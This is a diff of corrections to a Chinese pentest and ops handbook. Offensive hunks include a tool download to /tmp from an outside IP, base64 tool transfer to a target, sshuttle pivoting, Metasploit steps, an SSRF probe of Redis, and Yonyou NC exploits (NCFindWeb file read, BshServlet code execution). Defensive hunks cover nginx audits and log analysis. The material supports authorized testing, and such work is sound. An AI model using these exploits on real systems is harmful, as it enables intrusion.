@@ -444,7 +444,7 @@ wget -O /tmp/t http://203.0.113.10/t
 
 ```bash
 # 攻击机侧
-base64 -w0 tool.exe | split -b 200 - chunk_
+base64 -w0 tool.exe | split -b 200k - chunk_   # 分片大小按通道单次上限调，200 字节太小
 
 # 目标侧
 for f in chunk_*; do echo -n "$(cat $f)" >> /tmp/t.b64; done
@@ -2019,8 +2019,8 @@ location /static/ { root /var/www; }   # 实际路径 /var/www/static/
 ```bash
 nginx -t                       # 语法检查
 grep -rn "alias" /etc/nginx    # 逐个核对斜杠
-grep -rn "autoindex on"        # 是否有人打开
-grep -rn "add_header.*\$arg"   # 是否把参数写进头
+grep -rn "autoindex on" /etc/nginx        # 是否有人打开
+grep -rn "add_header.*\$arg" /etc/nginx   # 是否把参数写进头
 ```
 
 四条 grep 基本能覆盖上面四类问题的大部分实例。
@@ -4713,8 +4713,9 @@ GatewayPorts clientspecified  # 允许绑定非 127.0.0.1
 当内网有几十上百台机器需要访问时，逐条 `-L` 不现实。sshuttle 可以把整段子网路由到本机。
 
 ```bash
-# 安装（Linux 原生支持）
-sudo pip install sshuttle
+# 安装（新版 Debian/Kali 直 pip 会被 PEP 668 拦，用 apt 或 pipx）
+sudo apt install -y sshuttle
+# 或用 pipx：pipx install sshuttle
 
 # 把 10.0.0.0/24 整段子网代理到本机
 sshuttle -r user@10.0.0.1 10.0.0.0/24
@@ -4884,7 +4885,9 @@ msfconsole
 db_nmap 192.168.1.10            # 结果入数据库
 search type:exploit name:xxx    # 搜模块
 use exploit/...                 # 选择
-show options / set RHOSTS / run
+show options
+set RHOSTS 192.168.1.10
+run
 sessions -l / sessions -i 1     # 会话管理
 jobs -l / jobs -K               # 后台任务
 ```
@@ -6651,8 +6654,11 @@ awk '{print substr($4,2,14)}' access.log | sort | uniq -c
 如果前面有反向代理或 CDN，`$1` 全是代理 IP，直接统计会全算成一个人。看 `X-Forwarded-For`：
 
 ```bash
-# Nginx 日志格式里包含 XFF 时，取第一个非代理地址
-awk -F'"' '{print $1}' access.log | head
+# 先确认 XFF 在第几段（combined 末尾追加 $http_x_forwarded_for 时，它是倒数第二个引号段，最后一段是行尾空串）
+awk -F'"' 'NR==1 {n=NF; if($n=="") n--; printf "本行共 %d 段，XFF 段=[%s]\n", NF, $n}' access.log
+
+# 取该段逗号前的第一个地址（最外层代理写入的那个才可信），按出现次数排序
+awk -F'"' '{n=NF; if($n=="") n--; split($n,a,","); gsub(/^ +| +$/,"",a[1]); if(a[1]~/^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$/) print a[1]}' access.log | sort | uniq -c | sort -rn | head
 ```
 
 更稳的做法是让 Nginx 记录 `$http_x_forwarded_for`，并在日志格式里单独加一列。取的时候注意：XFF 可以被伪造，**边缘代理写入的那个 IP 才可信**。
@@ -11094,9 +11100,11 @@ NTLM 认证只用哈希证明"我知道口令"，不发口令本身。所以**�
 ## 四步装起来（Linux）
 
 ```bash
-# 1. 装 node_exporter
-wget https://github.com/prometheus/node_exporter/releases/latest/download/node_exporter-*.tar.gz
-tar xf node_exporter-*.tar.gz && cd node_exporter-*
+# 1. 装 node_exporter（先取版本号，别写死；latest/download 后面不支持通配符）
+V=$(curl -sL https://api.github.com/repos/prometheus/node_exporter/releases/latest \
+  | grep -o '"tag_name": *"v[^"]*"' | grep -o '[0-9][^"]*')
+wget https://github.com/prometheus/node_exporter/releases/download/v$V/node_exporter-$V.linux-amd64.tar.gz
+tar xf node_exporter-$V.linux-amd64.tar.gz && cd node_exporter-$V.linux-amd64
 ./node_exporter &          # 默认 9100
 
 # 2. 装 Prometheus，配一个抓取目标
@@ -12057,8 +12065,8 @@ ldap://127.0.0.1:389
 curl "http://target/api?url=http://127.0.0.1:6379"
 # 响应包含 Redis 响应 → SSRF 存在
 
-# 自动检测
-nuclei -t ssrf.yaml
+# 自动检测（nuclei 必须带目标，-tags 用内置模板更省事）
+nuclei -u http://target -tags ssrf
 ```
 
 ## 六、防御措施
@@ -15965,7 +15973,7 @@ curl -s "http://target/NCFindWeb?service=IPreAlertConfigService&filename=WEB-INF
 
 # 2. bsh：先打印版本，不执行业务命令
 curl -s -X POST "http://target/servlet/~ic/bsh.servlet.BshServlet" \
-  -d 'bsh.script=print(java.lang.Runtime.version())'
+  -d 'bsh.script=print(System.getProperty("java.version"))'
 ```
 
 回显里有 `1.8` 之类就是打穿了。**不要在客户生产上跑 `id`、`whoami` 之外的命令**，也不要写文件。
